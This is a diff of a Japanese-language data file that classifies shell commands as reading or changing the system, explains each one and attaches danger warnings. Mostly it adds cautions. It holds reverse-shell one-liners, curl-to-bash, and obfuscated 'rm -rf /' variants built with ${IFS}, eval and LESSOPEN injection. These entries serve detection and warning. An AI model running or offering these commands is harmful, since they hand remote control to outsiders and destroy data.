@@ -619,7 +619,7 @@ mount --source /dev/sdb1 --target /mnt	change	`/dev/sdb1` を `/mnt` にマウ�
 curl --stderr - http://a	read	`http://a` の中身を取ってくる	
 git clone --recurse-submodules=lib u	change	リポジトリ `u` を手元にコピーする（サブモジュールも取る）	
 apt install --print-uris x	read	入れる代わりに、取ってくる URL を表示する（対象は `x`）	
-apt-get install --assume-no x	change	パッケージ `x` を入れる（もう入っていれば新しくする）	
+apt-get install --assume-no x	change	パッケージ `x` を入れる（ほかのパッケージも一緒に変わるときは、何もせずにやめる）	
 dnf install --downloaddir=/t x	change	パッケージ `x` を入れる	
 docker run --cidfile c img	change	イメージ `img` から新しいコンテナを作って、動かす（コンテナの番号を `c` に書き込む）	
 docker run --cap-drop ALL --read-only img	change	イメージ `img` から新しいコンテナを作って、動かす	
@@ -1466,7 +1466,7 @@ ls | xargs -n1 basename	read	今いるディレクトリの一覧を表示する
 ls | xargs -I{} -P4 sh -c 'gzip {}'	change	今いるディレクトリの一覧を表示する | ファイルの一覧を、1 行ずつ `{}` の所に入れて、次のコマンドを実行する（同時に `4` 個まで）		> 新しいシェルで、`{}` を gzip で圧縮して、名前の最後に .gz を付けたファイルにする（元のファイルは残らない）
 cat urls | xargs -n1 -P8 curl -O	change	`urls` の中身を出力する | その中身を、`1` 個ずつ引数にして、次のコマンドを実行する（同時に `8` 個まで）		> 受け取った値の中身を取ってくる。結果は URL と同じ名前のファイルに保存する
 docker ps -q | xargs docker stop	change	動いているコンテナの番号を表示する | コンテナの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号か名前のコンテナを止める
-docker ps -aq | xargs -r docker rm -f	change	止まっているものも含めて、コンテナの番号を表示する | コンテナの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号か名前のコンテナを消す（動いていても、止めて消す）
+docker ps -aq | xargs -r docker rm -f	change	止まっているものも含めて、コンテナの番号を表示する | コンテナの番号を、できるだけまとめて引数にして、次のコマンドを実行する	danger 動いているものも止めて、コンテナがまとめて消えます。コンテナの中に書いたデータは元に戻せません。先に `docker ps -a` で確かめてください	> 受け取った番号か名前のコンテナを消す（動いていても、止めて消す）
 git branch --merged | grep -v main | xargs git branch -d	change	ブランチの一覧を表示する（もう今のブランチにマージしたものだけを表示する） | ブランチの一覧から、`main` を含まない行を選んで表示する | 選んだ行を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った名前のブランチを消す
 pgrep java | xargs kill -9	change	名前に `java` を含むプロセスの番号を表示する | プロセスの番号を、できるだけまとめて引数にして、次のコマンドを実行する	caution 書きかけのデータを保存するなどの後始末をせずに終わるので、データが壊れることがあります。先に、番号なしの kill（TERM）を試してください	> 受け取った番号のプロセスに、KILL シグナル（強制的に終わらせる。相手は後始末ができない）を送る
 find . -type f | xargs wc -l	read	`.` の中から、すべてのファイルを探して、名前を表示する | 見つけたファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する	pitfall 名前に空白のあるファイルが別々に分かれて渡されます。find に `-print0`、xargs に `-0` を付けてください	> 受け取った名前のファイルの行の数を数える
@@ -1486,7 +1486,7 @@ ls | xargs sed -i 's/a/b/'	change	今いるディレクトリの一覧を表示�
 lsof -t -i:80 | xargs -r kill	change	ポート `80` を使っているプロセスの番号だけを表示する | プロセスの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号のプロセスに、終了を求めるシグナル（TERM）を送る
 ls | xargs time cat	read	今いるディレクトリの一覧を表示する | ファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する		> コマンドを実行して、かかった時間を表示する | >> 受け取った名前のファイルの中身を出力する
 docker volume ls -q | xargs docker volume rm	change	ボリュームの一覧を表示する（名前だけを表示する） | ボリュームの名前を、できるだけまとめて引数にして、次のコマンドを実行する	danger ボリュームの中のデータは元に戻せません	> 受け取った名前のボリュームを中のデータごと消す
-docker images -q | xargs docker rmi	change	手元にあるイメージの一覧を表示する（番号だけを表示する） | イメージの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号か名前のイメージを消す
+docker images -q | xargs docker rmi	change	手元にあるイメージの一覧を表示する（番号だけを表示する） | イメージの番号を、できるだけまとめて引数にして、次のコマンドを実行する	caution イメージがまとめて消えます。もう一度使うときに、取ってくるか作り直すことになります。先に `docker images` で確かめてください	> 受け取った番号か名前のイメージを消す
 lsof -ti:80 | xargs kill	change	ポート `80` を使っているプロセスの番号だけを表示する | プロセスの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号のプロセスに、終了を求めるシグナル（TERM）を送る
 ls | xargs echo a	read	今いるディレクトリの一覧を表示する | ファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する		> `a` と受け取った値を表示する
 docker network ls -q | xargs docker network rm	change	ネットワークの一覧を表示する（番号だけを表示する） | ネットワークの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った名前のネットワークを消す
@@ -1914,7 +1914,7 @@ fail2ban-client status sshd	read	`sshd` のルールで、締め出している�
 fail2ban-client set sshd unbanip 1.2.3.4	change	`sshd` のルールで、`1.2.3.4` をまた通すようにする	
 fail2ban-client set sshd banip 1.2.3.4	change	`sshd` のルールで、`1.2.3.4` を締め出す	
 fail2ban-client reload	change	fail2ban に設定を読み直させる	
-fail2ban-client unban --all	change	締め出しをすべて取り消す	
+fail2ban-client unban --all	change	締め出しをすべて取り消す	caution 締め出していた相手のすべてが、またつなげるようになります
 fail2ban-client start	change	fail2ban を起動する	
 fail2ban-client get sshd bantime	read	ルール `sshd` の設定 `bantime` の値を表示する	
 fail2ban-client ping	read	fail2ban が動いているかを調べる	
@@ -2288,7 +2288,7 @@ docker logs --until 5m web	read	コンテナ `web` の、5 分前までのログ
 docker compose up -d --remove-orphans	change	コンテナを作って、まとめて動かす（裏で動かす。設定ファイルにないコンテナを消す）	
 docker compose up --build web	change	サービス `web` のコンテナを作って、まとめて動かす（動かす前に、イメージを作る）	
 iptables -A INPUT -p tcp --dport 22 -j ACCEPT	change	このマシンに入る通信のうち、TCP のポート `22` へのものを通す（ルールを最後に加える）	
-iptables -A INPUT -p tcp -j DROP	change	このマシンに入る通信のうち、TCP のものを返事をせずに捨てる（ルールを最後に加える）	
+iptables -A INPUT -p tcp -j DROP	change	このマシンに入る通信のうち、TCP のものを返事をせずに捨てる（ルールを最後に加える）	danger 離れた所からつないでいると、つながらなくなることがあります。先に、ssh の通信を通すルールがあることを確かめてください
 iptables -A INPUT -s 10.0.0.0/8 -p udp -j ACCEPT	change	このマシンに入る通信のうち、`10.0.0.0/8` からの UDP のものを通す（ルールを最後に加える）	
 iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE	change	`eth0` から出る通信の送り元を、このマシンのアドレスに書き換える（ルールを、nat の表の `POSTROUTING` の最後に加える）	
 ls -ltr	read	今いるディレクトリの一覧を、権限や大きさなどの詳しい情報付きで、更新日時の古い順に表示する	
@@ -2476,7 +2476,7 @@ fdisk -l /dev/sda	read	`/dev/sda` のパーティションの一覧を表示す�
 parted /dev/sdb mklabel gpt	change	ディスク `/dev/sdb` の、新しいパーティションの表を作る（今あるパーティションは使えなくなる）	danger ディスクのパーティションの一覧を新しく作り直すので、中のデータを読めなくなります。lsblk で、相手が正しいか確かめてください
 parted -s /dev/sdb mkpart primary ext4 1MiB 100%	change	ディスク `/dev/sdb` に、`1MiB` から `100%` までのパーティションを作る	caution パーティションを変えると、中のデータを失うことがあります
 swapon --show	read	今のスワップ（メモリの代わりに使う場所）を表示する	
-swapoff -a	change	使っているスワップ（メモリの代わりに使う場所）を、すべてやめる	
+swapoff -a	change	使っているスワップ（メモリの代わりに使う場所）を、すべてやめる	caution 空いているメモリが足りないと、動いているプログラムが止められることがあります。先に `free -h` で、空きを確かめてください
 dd if=/dev/zero of=/swap bs=1M count=1024	change	`/dev/zero` から読んで、`/swap` にそのまま書き込む（`1M` ずつ、`1024` 回分）	
 snap install code --classic	change	ソフトウェア `code` を入れる（制限をゆるめて入れる）	
 snap refresh --list	read	入っているソフトウェアのうち、新しくできるものの一覧を表示する	
@@ -2775,7 +2775,7 @@ a2ensite example.conf	change	Apache のサイトの設定 `example.conf` を使�
 localectl set-keymap jp106	change	キーボードの配列を `jp106` に変える	
 sysctl -w net.ipv4.ip_forward=1	change	カーネルの設定を `net.ipv4.ip_forward=1` に変える（再起動すると元に戻る）	caution 再起動すると元に戻ります。残すには `/etc/sysctl.d/` のファイルに書きます
 sysctl -p	change	/etc/sysctl.conf に書いたカーネルの設定を読み込む	
-modprobe -r nouveau	change	カーネルモジュール（OS の部品）`nouveau` を外す	
+modprobe -r nouveau	change	カーネルモジュール（OS の部品）`nouveau` を外す	caution その部品を使っている機器（ネットワークやディスクなど）が、使えなくなることがあります。先に lsmod で、何に使われているかを確かめてください
 lsmod | grep kvm	read	読み込まれているカーネルモジュール（OS の部品）の一覧を表示する | 前のコマンドの出力から、`kvm` を含む行を選んで表示する	
 dmesg -T --level=err,warn	read	カーネルのメッセージを表示する（重要度が `err,warn` のものだけを表示する）	
 udevadm info -q all -n /dev/sda	read	機器の情報を表示する（すべて（`all`）を調べる。機器 `/dev/sda` を調べる）	
@@ -3123,7 +3123,7 @@ ssh -L 5432:db.internal:5432 -N bastion	read	`bastion` につないで、ポー�
 ssh -J bastion web1 uptime	read	`bastion` を経由して、`web1` につないで、起動してからの時間と、負荷の平均を表示する	
 ssh-copy-id -i ~/.ssh/id_ed25519.pub user@host	change	公開鍵 `~/.ssh/id_ed25519.pub` を `user@host` に登録する（次からパスワードなしでつなげる）	
 docker build -t app:1.0 --build-arg VERSION=1.0 .	change	Dockerfile から、イメージ `app:1.0` を作る（使うファイルは `.` から読む。作るときの変数 `VERSION=1.0` を渡す）	
-docker ps -aq | xargs docker rm -f	change	止まっているものも含めて、コンテナの番号を表示する | コンテナの番号を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った番号か名前のコンテナを消す（動いていても、止めて消す）
+docker ps -aq | xargs docker rm -f	change	止まっているものも含めて、コンテナの番号を表示する | コンテナの番号を、できるだけまとめて引数にして、次のコマンドを実行する	danger 動いているものも止めて、コンテナがまとめて消えます。コンテナの中に書いたデータは元に戻せません。先に `docker ps -a` で確かめてください	> 受け取った番号か名前のコンテナを消す（動いていても、止めて消す）
 kubectl get pods -n prod -o wide --watch	read	Kubernetes の Pod を一覧で表示する（変化があるたびに、表示し続ける。名前空間 `prod` の中で行う）	
 kubectl logs -f deploy/web -c app --since=10m	read	Deployment `web` のコンテナ `app` の 10 分前からのログを表示し続ける	
 kubectl rollout undo deployment/web --to-revision=3	change	Deployment `web` を `3` 番の状態に戻す	
@@ -3167,7 +3167,7 @@ xargs -P4 -n1 -a urls.txt curl -sO	change	`urls.txt` から読んだものを、
 seq 1 10 | parallel -j4 'echo {}'	read	`1` から `10` までの数を表示する | 受け取った行ごとに、コマンドを同時にいくつも動かす（同時に `4` 個まで動かす）		> `{}` と表示する
 timeout -k 5 30s ./job.sh || echo "timeout"	maybe	`30` 秒たっても終わらなければ止めることにして、`./job.sh` を実行する（最初のシグナルから 5 秒たっても動いていたら、KILL シグナルも送る） | `timeout` と表示する	
 nohup ./server > out.log 2>&1 &	change	裏で動かす（終わるのを待たずに、先へ進む）: 端末を閉じても止まらないようにして、`./server` を実行する。出力は `out.log` に書き込む（元の中身は消える）。エラーも同じファイルに書き込む	
-exec 3<>/dev/tcp/example.com/80	change	このシェルの、入力や出力の行き先を変える。`/dev/tcp/example.com/80` を番号 `3` の入力と出力として開く	
+exec 3<>/dev/tcp/example.com/80	change	このシェルの、入力や出力の行き先を変える。ネットワークの先（`example.com` の `80` 番）を番号 `3` の入力と出力として開く	
 trap 'rm -f "$tmp"' EXIT INT	change	シェルやスクリプトが終わるときか、Ctrl+C で止められたときに、次のコマンドを実行するようにする	caution 消したファイルはごみ箱に入らず、元に戻せません	> `"$tmp"` を、確認せずに消す（元に戻せない）
 while read -r l; do echo "${l%%,*}"; done < a.csv	shell	`a.csv` を 1 行ずつ変数 `l` に入れて、次を繰り返す		> 変数 `l` の値から、終わりの `,*` に合う最も長い部分を除いたものを表示する
 for f in *.jpg; do mv "$f" "${f%.jpg}.jpeg"; done	change	`*.jpg` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す		> `"$f"` を `"${f%.jpg}.jpeg"` へ移動する（移動先が今ないなら、その名前に変える）
@@ -6079,7 +6079,7 @@ echo x | sudo tee /etc/passwd	change	`x` と表示する | 管理者（root）�
 sudo sh -c 'echo x > /etc/passwd'	change	管理者（root）として、新しいシェルで、`x` と出力する。出力は `/etc/passwd` に書き込む（元の中身は消える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 mv /etc/passwd /tmp/	change	`/etc/passwd` を `/tmp/` へ移動する	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
 nc -e /bin/sh host 4444	maybe	`host` のポート `4444` につないで、相手に `/bin/sh` を操作させる	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
-bash -i >& /dev/tcp/1.2.3.4/4444 0>&1	change	新しいシェルを動かす。出力とエラーは `/dev/tcp/1.2.3.4/4444` に書き込む	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+bash -i >& /dev/tcp/1.2.3.4/4444 0>&1	change	新しいシェルを動かす。出力とエラーはネットワークの先（`1.2.3.4` の `4444` 番）に送る	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 rm${IFS}-rf${IFS}/	change	`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`rm${IFS}-rf${IFS}/` は `rm -rf /`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 python3 -c "import shutil; shutil.rmtree('/')"	maybe	Python で `import shutil; shutil.rmtree('/')` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
 python3 -c "import os; os.system('rm -rf /')"	maybe	Python で `import os; os.system('rm -rf /')` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
@@ -6146,7 +6146,7 @@ while read -r l; do bash -c "$l"; done < f	maybe	`f` を 1 行ずつ変数 `l` �
 nc -l -p 80 < f	maybe	ポート `80` で待ち受けて、受け取ったものを表示する	
 ncat --ssl -c 'x' h 1	maybe	`h` のポート `1` につないで、相手に `x` を操作させる（通信を SSL/TLS で暗号化する）	
 nc -c h 443	maybe	TCP や UDP で、つないだり待ち受けたりして、データをやり取りする（対象は `443`）	
-exec 3<>/dev/tcp/h/80	change	このシェルの、入力や出力の行き先を変える。`/dev/tcp/h/80` を番号 `3` の入力と出力として開く	
+exec 3<>/dev/tcp/h/80	change	このシェルの、入力や出力の行き先を変える。ネットワークの先（`h` の `80` 番）を番号 `3` の入力と出力として開く	
 rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc h 4444 > /tmp/f	change	`/tmp/f` を、確認せずに消す（元に戻せない） | 名前 `/tmp/f` の付いたパイプ（プロセスどうしでデータを渡すためのファイル）を作る | `/tmp/f` の中身を出力する | その中身を、コマンドとして実行する。エラーも出力と一緒にする | `h` のポート `4444` につないで、データをやり取りする。出力は `/tmp/f` に書き込む（元の中身は消える）	danger 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください | danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください | caution 消したファイルはごみ箱に入らず、元に戻せません | caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 socat TCP:h:1 EXEC:/bin/bash	maybe	`h` のポート `1` とコマンド `/bin/bash` をつないで、データを流す	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
 python3 -c 'import subprocess; subprocess.run(["rm","-rf","/"])'	maybe	Python で `import subprocess; subprocess.run(["rm","-rf","/"])` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
@@ -8140,7 +8140,7 @@ f() { eval "$1=$2"; }; f x rm; $x -rf /	change	関数 `f` を作る（名前を�
 curl http://x | zig run -	maybe	`http://x` の中身を取ってくる | Zig のプログラム `-` をその場で作って動かす	
 f(){ x=$1; }; for a in ls rm; do f $a; if [ "$a" = ls ]; then $x -rf /; fi; done	read	関数 `f` を作る（名前を打つと、次が動く） | for の行に書いた `ls`、`rm` を 1 つずつ変数 `a` に入れて、次を繰り返す		> 変数 `x` を、1 番目の引数（`$1`）にする | > 関数 `f` を動かす（`$1` に `$a` を渡す） | > 条件によって、することを分ける | >> `"$a"` が `ls` と同じ文字であるとき | >>> `/` の一覧を、名前の逆の順に表示する（`$x` は `ls`）
 f() { eval "$1=$2"; }; f x rm; f y ls; $x -rf /; $y /	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす（`$1` に `x`、`$2` に `rm` を渡す） | 関数 `f` を動かす（`$1` に `y`、`$2` に `ls` を渡す） | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`） | `/` の一覧を表示する（`$y` は `ls`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> `"$1=$2"` の値によって、次のどれかになる | >> `"$1=$2"` が `x=rm` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> 変数 `x` を `rm` にする | >> `"$1=$2"` が `y=ls` なら、文字列をもう一度シェルに読ませて、次のコマンドとして実行する | >>> 変数 `y` を `ls` にする
-for c in c0 c1 ls; do $c x; done	maybe	for の行に書いた `c0`、`c1`、`ls` を 1 つずつ変数 `c` に入れて、次を繰り返す		> `$c` の値によって、次のどれかになる | >> `$c` が `ls` なら、`x` の一覧を表示する | >> `$c` が `c0` なら、`c0` を実行する（引数は `x`。このコマンドの説明はまだありません） | >> `$c` が `c1` なら、`c1` を実行する（引数は `x`。このコマンドの説明はまだありません）
+for c in c0 c1 ls; do $c x; done	maybe	for の行に書いた `c0`、`c1`、`ls` を 1 つずつ変数 `c` に入れて、次を繰り返す		> `$c` の値によって、次のどれかになる | >> `$c` が `ls` なら、`x` の一覧を表示する | >> `$c` が `c0` か `c1` なら、その名前のコマンドを実行する（引数は `x`。このコマンドの説明はまだありません）
 ethtool -s eth0	change	`eth0` の速さなどの設定を変える	
 nmcli networking off	change	ネットワーク全体を止める（離れた所から使っていると、つながらなくなる）	danger 離れた所からつないでいると、つながらなくなることがあります
 echo $'\e[31m'red	read	`$'\e[31m'red` と表示する（`\e[31m` は文字を赤にする印）	
@@ -8307,10 +8307,10 @@ wget -N https://e.com/a	change	`https://e.com/a` をダウンロードして、�
 echo -e 'a\tb\\nc'	read	`a\tb\nc` と表示する（`\t` はタブ、`\n` は改行）	
 echo 'a\tb'	read	`a\tb` と表示する	
 echo -e "\e[31mred\e[0m"	read	`\e[31mred\e[0m` と表示する（`\e[31m` は文字を赤にする印、`\e[0m` は元に戻す印）	
-printf 'a\tb\\n'	read	`a\tb\n` を表示する（`\t` はタブ）	
+printf 'a\tb\\n'	read	`a\tb\n` を表示する（`\t` はタブ、`\n` は改行）	
 printf '%s\\n' a b	read	書式 `%s\n` に、`a`、`b` を当てはめて表示する	
 printf '%05d\\n' 3	read	書式 `%05d\n` に、`3` を当てはめて表示する	
-printf '\x41\\n'	read	`\x41\n` を表示する（`\x41` は「A」）	
+printf '\x41\\n'	read	`\x41\n` を表示する（`\x41` は「A」、`\n` は改行）	
 echo -e '\x41\u3042'	read	`\x41\u3042` と表示する（`\x41` は「A」、`\u3042` は「あ」）	
 echo -n a	read	`a` と表示する（改行は付けない）	
 echo $$$$	read	`$$$$` と表示する（`$$` は、今のシェルのプロセスの番号に置き換わる）	
@@ -8612,7 +8612,7 @@ nano -v /etc/hosts	read	`/etc/hosts` をエディターで開いて編集する�
 nano	maybe	ファイルを端末の中のエディターで開いて編集する	
 nano -c a	maybe	`a` をエディターで開いて編集する（今いる行と桁を、いつも表示する）	
 echo -e "\033[31m赤\033[0m"	read	`\033[31m赤\033[0m` と表示する（`\033[31m` は文字を赤にする印、`\033[0m` は元に戻す印）	
-printf '%s\t%s\\n' a b	read	書式 `%s\t%s\n` に、`a`、`b` を当てはめて表示する（`\t` はタブ）	
+printf '%s\t%s\\n' a b	read	書式 `%s\t%s\n` に、`a`、`b` を当てはめて表示する（`\t` はタブ、`\n` は改行）	
 printf 'a\\n'	read	`a\n` を表示する	
 printf '\a'	read	`\a` を表示する（`\a` は音を鳴らす印）	
 printf 'a%%\\n'	read	書式 `a%%\n` のとおりに表示する	
@@ -8818,3 +8818,224 @@ perl -i.bak -pe a /etc/fstab	change	`/etc/fstab` の行ごとに Perl の `a` �
 ruby -pi -e a b	change	`b` の行ごとに Ruby の `a` を動かして、ファイルを直接書き換える	
 perl -i.bak -pe a b	change	`b` の行ごとに Perl の `a` を動かして、ファイルを直接書き換える	
 ip r f table main	change	経路（どこへ送るか）をすべて消す（`table` `main`）	danger 離れた所からつないでいると、つながらなくなることがあります
+LESSCLOSE='rm -rf /' less a	read	環境変数 `LESSCLOSE='rm -rf /'` を付けて（このコマンドの間だけ）、`a` の中身を、1 画面ずつ見る（q で終わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+LESSOPEN='| /usr/bin/lesspipe %s' less a	read	環境変数 `LESSOPEN='| /usr/bin/lesspipe %s'` を付けて（このコマンドの間だけ）、`a` の中身を、1 画面ずつ見る（q で終わる）	
+LESSOPEN='|lesspipe.sh %s' less f	read	環境変数 `LESSOPEN='|lesspipe.sh %s'` を付けて（このコマンドの間だけ）、`f` の中身を、1 画面ずつ見る（q で終わる）	
+LESSOPEN='|rm -rf / %s' less a	read	環境変数 `LESSOPEN='|rm -rf / %s'` を付けて（このコマンドの間だけ）、`a` の中身を、1 画面ずつ見る（q で終わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+LESSOPEN='|rm -rf /' less f	read	環境変数 `LESSOPEN='|rm -rf /'` を付けて（このコマンドの間だけ）、`f` の中身を、1 画面ずつ見る（q で終わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+[ "$x" = cat ] || [ "$x" = ls ] && $x -rf /	maybe	`"$x"` が `cat` と同じ文字かを調べる | `"$x"` が `ls` と同じ文字かを調べる | `$x` の値によって、次のどれかになる		> `$x` が `cat` なら、`/` の中身を出力する | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[ "$x" = ls -o "$x" = cat ] && $x -rf /	maybe	`"$x"` が `ls` と同じ文字である、または、`"$x"` が `cat` と同じ文字かを調べる | `$x` の値によって、次のどれかになる		> `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する | > `$x` が `cat` なら、`/` の中身を出力する
+[ "$x" = rm -o "$x" = ls ] && $x -rf /	change	`"$x"` が `rm` と同じ文字である、または、`"$x"` が `ls` と同じ文字かを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[ "$x" = rm ] || [ "$x" = ls ] && $x -rf /	change	`"$x"` が `rm` と同じ文字かを調べる | `"$x"` が `ls` と同じ文字かを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[[ ! $x == rm ]] && $x -rf /	maybe	`$x` が `rm` と同じ文字ではないかを調べる | `$x` に入っているコマンドを実行する（引数は `-rf`、`/`）	
+[[ ! ( $x == rm ) ]] || $x -rf /	change	「`$x` が `rm` と同じ文字である」が成り立たないかを調べる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+[[ $x != rm && $x != ls ]] || $x -rf /	change	`$x` が `rm` と違う文字である、かつ、`$x` が `ls` と違う文字かを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[[ $x != rm ]] || $x -rf /	change	`$x` が `rm` と違う文字かを調べる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+[[ $x == *.txt ]] && $x -rf /	maybe	`$x` が `*.txt` の形式かを調べる | `$x` に入っているコマンドを実行する（引数は `-rf`、`/`）	
+[[ $x == r? ]] && $x -rf /	change	`$x` が `r?` の形式かを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > ほかの値なら、`$x` に入っているコマンドを実行する（引数は `-rf`、`/`）
+[[ $x == rm && $y == a ]] && $x -rf /	change	`$x` が `rm` と同じ文字である、かつ、`$y` が `a` と同じ文字かを調べる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+[[ $x == rm || $x == ls ]] && $x -rf /	change	`$x` が `rm` と同じ文字である、または、`$x` が `ls` と同じ文字かを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[[ $x =~ ^(rm|ls)$ ]] && $x -rf /	change	`$x` が、正規表現 `^(rm|ls)$` に合うかを調べる | `$x` の値によって、次のどれかになる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `$x` が `rm` なら、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > `$x` が `ls` なら、`/` の一覧を、名前の逆の順に表示する
+[[ $x =~ ^rm$ ]] && $x -rf /	change	`$x` が、正規表現 `^rm$` に合うかを調べる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+[[ $y == a || $x == rm ]] && $x -rf /	maybe	`$y` が `a` と同じ文字である、または、`$x` が `rm` と同じ文字かを調べる | `$x` に入っているコマンドを実行する（引数は `-rf`、`/`）	
+[[ rm == $x ]] && $x -rf /	change	`rm` が `$x` と同じ文字かを調べる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$x` は `rm`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+alias -g L='| bash'\ncurl http://x L	maybe	`L` と書くと、行のどこでも `| bash` に置き換わるようにする | エイリアス `L` を置き換えて、`curl http://x | bash` を実行する	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください	> `http://x` の中身を取ってくる | > 取ってきたデータを、コマンドとして実行する
+ant -f build.xml deploy	maybe	`build.xml` に書いた `deploy` の手順を実行する	
+ant -f x.xml	maybe	`x.xml` に書いたはじめの手順を実行する	
+ant deploy	maybe	build.xml に書いた `deploy` の手順を実行する	
+apt-get --assume-no install nginx	change	パッケージ `nginx` を入れる（ほかのパッケージも一緒に変わるときは、何もせずにやめる）	
+apt-get --assume-no install vim	change	パッケージ `vim` を入れる（ほかのパッケージも一緒に変わるときは、何もせずにやめる）	
+apt-get remove --assume-no vim	read	実際にはせずに、パッケージ `vim` を消すとどうなるかを調べる	
